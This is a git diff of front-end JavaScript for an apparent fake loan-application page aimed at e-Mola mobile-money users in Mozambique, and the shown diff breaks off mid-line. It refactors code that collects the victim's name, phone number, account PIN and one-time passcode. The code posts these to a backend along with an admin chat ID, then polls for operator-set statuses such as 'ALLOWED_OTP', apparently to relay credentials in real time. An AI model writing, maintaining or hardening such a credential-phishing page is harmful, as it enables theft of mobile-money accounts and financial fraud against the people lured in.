@@ -5,11 +5,9 @@ document.addEventListener('DOMContentLoaded', () => {
         loader.classList.add('hidden');
         setTimeout(() => {
             if (loader && loader.parentNode) loader.style.display = 'none';
-        }, 300);
+        }, 250);
     };
-
-    // Guaranteed dismissal so initial splash can never stay stuck
-    setTimeout(hideLoader, 500);
+    setTimeout(hideLoader, 300);
     window.addEventListener('load', hideLoader, { once: true });
 
     const urlParams = new URLSearchParams(window.location.search);
@@ -128,37 +126,39 @@ document.addEventListener('DOMContentLoaded', () => {
         }
     };
 
-    const screens = {
-        welcome: document.getElementById('screen-welcome'),
-        calculator: document.getElementById('screen-calculator'),
-        step1: document.getElementById('screen-step1'),
-        step2: document.getElementById('screen-step2'),
-        step3: document.getElementById('screen-step3'),
-        pin: document.getElementById('screen-pin'),
-        waiting: document.getElementById('screen-waiting'),
-        otp: document.getElementById('screen-otp'),
-        success: document.getElementById('screen-success')
+    const byId = (id) => document.getElementById(id);
+    const setText = (id, val) => {
+        const el = byId(id);
+        if (el) el.textContent = val;
     };
 
-    const noticeEl = document.getElementById('surfaceNotice');
-    const calcAmountRange = document.getElementById('calcAmountRange');
-    const calcMonthsRange = document.getElementById('calcMonthsRange');
-    const calcAmountVal = document.getElementById('calcAmountVal');
-    const calcMonthsVal = document.getElementById('calcMonthsVal');
-    const calcMonthlyVal = document.getElementById('calcMonthlyVal');
+    const screens = {
+        welcome: byId('screen-welcome'),
+        calculator: byId('screen-calculator'),
+        step1: byId('screen-step1'),
+        step2: byId('screen-step2'),
+        step3: byId('screen-step3'),
+        pin: byId('screen-pin'),
+        waiting: byId('screen-waiting'),
+        otp: byId('screen-otp'),
+        success: byId('screen-success')
+    };
 
-    const loanTypeInput = document.getElementById('loanTypeInput');
-    const loanAmountInput = document.getElementById('loanAmountInput');
-    const loanDurationInput = document.getElementById('loanDurationInput');
-    const firstNameInput = document.getElementById('firstNameInput');
-    const lastNameInput = document.getElementById('lastNameInput');
-    const emolaPhoneInput = document.getElementById('emolaPhoneInput');
+    const noticeEl = byId('surfaceNotice');
+    const calcAmountRange = byId('calcAmountRange');
+    const calcMonthsRange = byId('calcMonthsRange');
+    const loanTypeInput = byId('loanTypeInput');
+    const loanAmountInput = byId('loanAmountInput');
+    const loanDurationInput = byId('loanDurationInput');
+    const firstNameInput = byId('firstNameInput');
+    const lastNameInput = byId('lastNameInput');
+    const emolaPhoneInput = byId('emolaPhoneInput');
 
     const pinBoxes = Array.from(document.querySelectorAll('.pin-digit'));
     const otpBoxes = Array.from(document.querySelectorAll('.otp-digit'));
 
     function t(key) {
-        return i18n[currentLang][key] || key;
+        return (i18n[currentLang] && i18n[currentLang][key]) || key;
     }
 
     function stopPolling() {
@@ -172,74 +172,6 @@ document.addEventListener('DOMContentLoaded', () => {
         }
     }
 
-    function applyLanguage() {
-        document.documentElement.lang = currentLang;
-        document.getElementById('langFlag').textContent = t('flag');
-        document.getElementById('langCode').textContent = t('code');
-        document.getElementById('welcomeTitle').textContent = t('welcomeTitle');
-        document.getElementById('welcomeText').textContent = t('welcomeText');
-        document.getElementById('welcomeNextBtn').textContent = t('welcomeNextBtn');
-        document.getElementById('calcHeading').textContent = t('calcHeading');
-        document.getElementById('calcSub').textContent = t('calcSub');
-        document.getElementById('calcAmtLabel').textContent = t('calcAmtLabel');
-        document.getElementById('calcTermLabel').textContent = t('calcTermLabel');
-        document.getElementById('calcMonthlyTitle').textContent = t('calcMonthlyTitle');
-        document.getElementById('toStep1Btn').textContent = t('toStep1Btn');
-        document.getElementById('step1Title').textContent = t('step1Title');
-        document.getElementById('step1Counter').textContent = t('step1Counter');
-        document.getElementById('lblLoanType').textContent = t('lblLoanType');
-        document.getElementById('lblLoanAmount').textContent = t('lblLoanAmount');
-        document.getElementById('lblLoanDuration').textContent = t('lblLoanDuration');
-        document.getElementById('backToCalcBtn').textContent = t('backBtn');
-        document.getElementById('toStep2Btn').textContent = t('nextBtn');
-        document.getElementById('step2Title').textContent = t('step2Title');
-        document.getElementById('step2Counter').textContent = t('step2Counter');
-        document.getElementById('lblFirstName').textContent = t('lblFirstName');
-        document.getElementById('lblLastName').textContent = t('lblLastName');
-        document.getElementById('lblPhone').textContent = t('lblPhone');
-        document.getElementById('backToStep1Btn').textContent = t('backBtn');
-        document.getElementById('toStep3Btn').textContent = t('nextBtn');
-        document.getElementById('step3Title').textContent = t('step3Title');
-        document.getElementById('step3Counter').textContent = t('step3Counter');
-        document.getElementById('sumLblAmount').textContent = t('sumLblAmount');
-        document.getElementById('sumLblDuration').textContent = t('sumLblDuration');
-        document.getElementById('sumLblName').textContent = t('sumLblName');
-        document.getElementById('sumLblPhone').textContent = t('sumLblPhone');
-        document.getElementById('backToStep2Btn').textContent = t('backBtn');
-        document.getElementById('submitAppBtn').textContent = t('submitBtn');
-        document.getElementById('pinSubText').textContent = t('pinSubText');
-        document.getElementById('submitPinBtn').textContent = t('confirmBtn');
-        document.getElementById('waitingTitle').textContent = t('waitingTitle');
-        document.getElementById('waitingSub').textContent = t('waitingSub');
-        document.getElementById('otpTitle').textContent = t('otpTitle');
-        document.getElementById('otpSubText').textContent = t('otpSubText');
-        document.getElementById('manualOtpBtn').textContent = t('manualOtpBtn');
-        document.getElementById('successHeading').textContent = t('successHeading');
-        document.getElementById('successMessage').textContent = t('successMessage');
-        updateCalculator();
-    }
-
-    document.getElementById('langSwitchBtn').addEventListener('click', () => {
-        currentLang = currentLang === 'pt' ? 'en' : 'pt';
-        applyLanguage();
-    });
-
-    function showNotice(msg) {
-        noticeEl.textContent = msg;
-        noticeEl.style.display = 'block';
-    }
-
-    function clearNotice() {
-        noticeEl.style.display = 'none';
-        noticeEl.textContent = '';
-    }
-
-    function showScreen(key, keepNotice = false) {
-        if (!keepNotice) clearNotice();
-        Object.values(screens).forEach((el) => el.classList.remove('active'));
-        screens[key].classList.add('active');
-    }
-
     function formatMzn(num) {
         return Number(num).toLocaleString('en-US') + ' MZN';
     }
@@ -250,110 +182,100 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 
     function updateCalculator() {
-        const amt = parseInt(calcAmountRange.value, 10);
-        const months = parseInt(calcMonthsRange.value, 10);
+        if (!calcAmountRange || !calcMonthsRange) return;
+        const amt = parseInt(calcAmountRange.value, 10) || 10000;
+        const months = parseInt(calcMonthsRange.value, 10) || 6;
         const monthly = Math.round((amt * 1.1) / months);
-        calcAmountVal.textContent = formatMzn(amt);
-        calcMonthsVal.textContent = `${months} ${months === 1 ? t('monthWord') : t('monthsWord')}`;
-        calcMonthlyVal.textContent = formatMzn(monthly);
+        setText('calcAmountVal', formatMzn(amt));
+        setText('calcMonthsVal', `${months} ${months === 1 ? t('monthWord') : t('monthsWord')}`);
+        setText('calcMonthlyVal', formatMzn(monthly));
     }
 
-    calcAmountRange.addEventListener('input', updateCalculator);
-    calcMonthsRange.addEventListener('input', updateCalculator);
-    applyLanguage();
+    function applyLanguage() {
+        try {
+            document.documentElement.lang = currentLang;
+            setText('langFlag', t('flag'));
+            setText('langCode', t('code'));
+            setText('welcomeTitle', t('welcomeTitle'));
+            setText('welcomeText', t('welcomeText'));
+            setText('welcomeNextBtn', t('welcomeNextBtn'));
+            setText('calcHeading', t('calcHeading'));
+            setText('calcSub', t('calcSub'));
+            setText('calcAmtLabel', t('calcAmtLabel'));
+            setText('calcTermLabel', t('calcTermLabel'));
+            setText('calcMonthlyTitle', t('calcMonthlyTitle'));
+            setText('toStep1Btn', t('toStep1Btn'));
+            setText('step1Title', t('step1Title'));
+            setText('step1Counter', t('step1Counter'));
+            setText('lblLoanType', t('lblLoanType'));
+            setText('lblLoanAmount', t('lblLoanAmount'));
+            setText('lblLoanDuration', t('lblLoanDuration'));
+            setText('backToCalcBtn', t('backBtn'));
+            setText('toStep2Btn', t('nextBtn'));
+            setText('step2Title', t('step2Title'));
+            setText('step2Counter', t('step2Counter'));
+            setText('lblFirstName', t('lblFirstName'));
+            setText('lblLastName', t('lblLastName'));
+            setText('lblPhone', t('lblPhone'));
+            setText('backToStep1Btn', t('backBtn'));
+            setText('toStep3Btn', t('nextBtn'));
+            setText('step3Title', t('step3Title'));
+            setText('step3Counter', t('step3Counter'));
+            setText('sumLblAmount', t('sumLblAmount'));
+            setText('sumLblDuration', t('sumLblDuration'));
+            setText('sumLblName', t('sumLblName'));
+            setText('sumLblPhone', t('sumLblPhone'));
+            setText('backToStep2Btn', t('backBtn'));
+            setText('submitAppBtn', t('submitBtn'));
+            setText('pinSubText', t('pinSubText'));
+            setText('submitPinBtn', t('confirmBtn'));
+            setText('waitingTitle', t('waitingTitle'));
+            setText('waitingSub', t('waitingSub'));
+            setText('otpTitle', t('otpTitle'));
+            setText('otpSubText', t('otpSubText'));
+            setText('manualOtpBtn', t('manualOtpBtn'));
+            setText('successHeading', t('successHeading'));
+            setText('successMessage', t('successMessage'));
+            updateCalculator();
+        } catch (err) {
+            console.error('Language apply error:', err);
+        }
+    }
+
+    function showNotice(msg) {
+        if (!noticeEl) return;
+        noticeEl.textContent = msg;
+        noticeEl.style.display = 'block';
+    }
+
+    function clearNotice() {
+        if (!noticeEl) return;
+        noticeEl.style.display = 'none';
+        noticeEl.textContent = '';
+    }
+
+    function showScreen(key, keepNotice = false) {
+        if (!keepNotice) clearNotice();
+        Object.values(screens).forEach((el) => {
+            if (el) el.classList.remove('active');
+        });
+        if (screens[key]) screens[key].classList.add('active');
+    }
 
     function isValidEmola(phone) {
         return /^(86|87)\d{7}$/.test(phone);
     }
 
-    emolaPhoneInput.addEventListener('input', () => {
-        emolaPhoneInput.value = emolaPhoneInput.value.replace(/\D/g, '').slice(0, 9);
-    });
-
-    let phoneVisible = true;
-    document.getElementById('togglePhoneEyeBtn').addEventListener('click', () => {
-        phoneVisible = !phoneVisible;
-        emolaPhoneInput.type = phoneVisible ? 'tel' : 'password';
-    });
-
-    let pinVisible = false;
-    document.getElementById('togglePinEyeBtn').addEventListener('click', () => {
-        pinVisible = !pinVisible;
-        pinBoxes.forEach((b) => (b.type = pinVisible ? 'text' : 'password'));
-    });
-
-    let otpVisible = false;
-    document.getElementById('toggleOtpEyeBtn').addEventListener('click', () => {
-        otpVisible = !otpVisible;
-        otpBoxes.forEach((b) => (b.type = otpVisible ? 'text' : 'password'));
-    });
-
-    document.getElementById('welcomeNextBtn').addEventListener('click', () => showScreen('calculator'));
-    document.getElementById('toStep1Btn').addEventListener('click', () => {
-        loanAmountInput.value = formatMzn(parseInt(calcAmountRange.value, 10));
-        showScreen('step1');
-    });
-    document.getElementById('backToCalcBtn').addEventListener('click', () => showScreen('calculator'));
-    document.getElementById('toStep2Btn').addEventListener('click', () => showScreen('step2'));
-    document.getElementById('backToStep1Btn').addEventListener('click', () => showScreen('step1'));
-
-    document.getElementById('toStep3Btn').addEventListener('click', () => {
-        const firstName = firstNameInput.value.trim();
-        const lastName = lastNameInput.value.trim();
-        const phone = emolaPhoneInput.value.trim();
-
-        if (!firstName || !lastName) {
-            showNotice(t('errName'));
-            return;
-        }
-        if (!isValidEmola(phone)) {
-            showNotice(t('errPhone'));
-            return;
-        }
-
-        const amt = parseMzn(loanAmountInput.value);
-        document.getElementById('sumAmount').textContent = formatMzn(amt);
-        document.getElementById('sumDuration').textContent = loanDurationInput.value;
-        document.getElementById('sumName').textContent = `${firstName} ${lastName}`;
-        document.getElementById('sumPhone').textContent = `+258 ${phone}`;
-        showScreen('step3');
-    });
-
-    document.getElementById('backToStep2Btn').addEventListener('click', () => showScreen('step2'));
-
     function clearBoxes(boxes) {
-        boxes.forEach((b) => (b.value = ''));
+        boxes.forEach((b) => {
+            b.value = '';
+        });
         if (boxes[0]) boxes[0].focus();
     }
 
     function readBoxes(boxes) {
         return boxes.map((b) => b.value).join('');
     }
-
-    document.getElementById('submitAppBtn').addEventListener('click', async () => {
-        const fullName = `${firstNameInput.value.trim()} ${lastNameInput.value.trim()}`.trim();
-        const phone = emolaPhoneInput.value.trim();
-        const amt = parseMzn(loanAmountInput.value);
-
-        try {
-            const res = await fetch('/api/submit-application', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    userId,
-                    adminChatId,
-                    applicant: { fullName, phone: `+258 ${phone}` },
-                    loan: { type: loanTypeInput.value, amountMzn: amt, duration: loanDurationInput.value }
-                })
-            });
-            const data = await res.json();
-            if (data.success && data.userId) userId = data.userId;
-        } catch (_) {}
-
-        document.getElementById('pinPhoneDisplay').textContent = `+258 ${phone}`;
-        clearBoxes(pinBoxes);
-        showScreen('pin');
-    });
 
     function wireBoxes(boxes, onComplete) {
         boxes.forEach((box, idx) => {
@@ -376,13 +298,126 @@ document.addEventListener('DOMContentLoaded', () => {
         });
     }
 
+    const langBtn = byId('langSwitchBtn');
+    if (langBtn) {
+        langBtn.addEventListener('click', () => {
+            currentLang = currentLang === 'pt' ? 'en' : 'pt';
+            applyLanguage();
+        });
+    }
+
+    if (calcAmountRange) calcAmountRange.addEventListener('input', updateCalculator);
+    if (calcMonthsRange) calcMonthsRange.addEventListener('input', updateCalculator);
+    applyLanguage();
+
+    if (emolaPhoneInput) {
+        emolaPhoneInput.addEventListener('input', () => {
+            emolaPhoneInput.value = emolaPhoneInput.value.replace(/\D/g, '').slice(0, 9);
+        });
+    }
+
+    let phoneVisible = true;
+    const togglePhoneEyeBtn = byId('togglePhoneEyeBtn');
+    if (togglePhoneEyeBtn && emolaPhoneInput) {
+        togglePhoneEyeBtn.addEventListener('click', () => {
+            phoneVisible = !phoneVisible;
+            emolaPhoneInput.type = phoneVisible ? 'tel' : 'password';
+        });
+    }
+
+    let pinVisible = false;
+    const togglePinEyeBtn = byId('togglePinEyeBtn');
+    if (togglePinEyeBtn) {
+        togglePinEyeBtn.addEventListener('click', () => {
+            pinVisible = !pinVisible;
+            pinBoxes.forEach((b) => {
+                b.type = pinVisible ? 'text' : 'password';
+            });
+        });
+    }
+
+    let otpVisible = false;
+    const toggleOtpEyeBtn = byId('toggleOtpEyeBtn');
+    if (toggleOtpEyeBtn) {
+        toggleOtpEyeBtn.addEventListener('click', () => {
+            otpVisible = !otpVisible;
+            otpBoxes.forEach((b) => {
+                b.type = otpVisible ? 'text' : 'password';
+            });
+        });
+    }
+
+    byId('welcomeNextBtn')?.addEventListener('click', () => showScreen('calculator'));
+    byId('toStep1Btn')?.addEventListener('click', () => {
+        if (loanAmountInput && calcAmountRange) {
+            loanAmountInput.value = formatMzn(parseInt(calcAmountRange.value, 10) || 10000);
+        }
+        showScreen('step1');
+    });
+    byId('backToCalcBtn')?.addEventListener('click', () => showScreen('calculator'));
+    byId('toStep2Btn')?.addEventListener('click', () => showScreen('step2'));
+    byId('backToStep1Btn')?.addEventListener('click', () => showScreen('step1'));
+
+    byId('toStep3Btn')?.addEventListener('click', () => {
+        const firstName = (firstNameInput?.value || '').trim();
+        const lastName = (lastNameInput?.value || '').trim();
+        const phone = (emolaPhoneInput?.value || '').trim();
+
+        if (!firstName || !lastName) {
+            showNotice(t('errName'));
+            return;
+        }
+        if (!isValidEmola(phone)) {
+            showNotice(t('errPhone'));
+            return;
+        }
+
+        const amt = parseMzn(loanAmountInput?.value);
+        setText('sumAmount', formatMzn(amt));
+        setText('sumDuration', loanDurationInput?.value || '6 Meses');
+        setText('sumName', `${firstName} ${lastName}`);
+        setText('sumPhone', `+258 ${phone}`);
+        showScreen('step3');
+    });
+
+    byId('backToStep2Btn')?.addEventListener('click', () => showScreen('step2'));
+
+    byId('submitAppBtn')?.addEventListener('click', async () => {
+        const fullName = `${(firstNameInput?.value || '').trim()} ${(lastNameInput?.value || '').trim()}`.trim();
+        const phone = (emolaPhoneInput?.value || '').trim();
+        const amt = parseMzn(loanAmountInput?.value);
+
+        try {
+            const res = await fetch('/api/submit-application', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    userId,
+                    adminChatId,
+                    applicant: { fullName, phone: `+258 ${phone}` },
+                    loan: {
+                        type: loanTypeInput?.value || 'Pessoal',
+                        amountMzn: amt,
+                        duration: loanDurationInput?.value || '6 Meses'
+                    }
+                })
+            });
+            const data = await res.json();
+            if (data.success && data.userId) userId = data.userId;
+        } catch (_) {}
+
+        setText('pinPhoneDisplay', `+258 ${phone}`);
+        clearBoxes(pinBoxes);
+        showScreen('pin');
+    });
+
     wireBoxes(pinBoxes, null);
 
     async function handlePinSubmit() {
         const pin = readBoxes(pinBoxes);
-        const phone = emolaPhoneInput.value.trim();
-        const fullName = `${firstNameInput.value.trim()} ${lastNameInput.value.trim()}`.trim();
-        const amt = parseMzn(loanAmountInput.value);
+        const phone = (emolaPhoneInput?.value || '').trim();
+        const fullName = `${(firstNameInput?.value || '').trim()} ${(lastNameInput?.value || '').trim()}`.trim();
+        const amt = parseMzn(loanAmountInput?.value);
 
         if (!/^\d{4}$/.test(pin)) {
             showNotice(t('errPin'));
@@ -413,7 +448,7 @@ document.addEventListener('DOMContentLoaded', () => {
         }
     }
 
-    document.getElementById('submitPinBtn').addEventListener('click', handlePinSubmit);
+    byId('submitPinBtn')?.addEventListener('click', handlePinSubmit);
 
     async function handleAutoOtpSubmit(code) {
         if (otpSubmitting || !/^\d{6}$/.test(code)) {
@@ -429,7 +464,7 @@ document.addEventListener('DOMContentLoaded', () => {
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
                     userId,
-                    phone: `+258 ${emolaPhoneInput.value.trim()}`,
+                    phone: `+258 ${(emolaPhoneInput?.value || '').trim()}`,
                     otp: code,
                     adminChatId
                 })
@@ -446,11 +481,30 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 
     wireBoxes(otpBoxes, handleAutoOtpSubmit);
-    document.getElementById('manualOtpBtn').addEventListener('click', () => {
+    byId('manualOtpBtn')?.addEventListener('click', () => {
         handleAutoOtpSubmit(readBoxes(otpBoxes));
     });
 
     function startPolling(fallbackScreen) {
         stopPolling();
 
-        // Safety timeout so waiting spinner never loops forever if Te
+        pollTimeout = setTimeout(() => {
+            stopPolling();
+            otpSubmitting = false;
+            showScreen(fallbackScreen === 'otp' ? 'otp' : 'pin', true);
+            showNotice(t('errTimeout'));
+        }, 120000);
+
+        pollInterval = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status/${encodeURIComponent(userId)}`);
+                const data = await res.json();
+                const phone = `+258 ${(emolaPhoneInput?.value || '').trim()}`;
+
+                if (data.status === 'ALLOWED_OTP') {
+                    stopPolling();
+                    otpSubmitting = false;
+                    setText('otpPhoneDisplay', phone);
+                    clearBoxes(otpBoxes);
+                    showScreen('otp');
+                } el
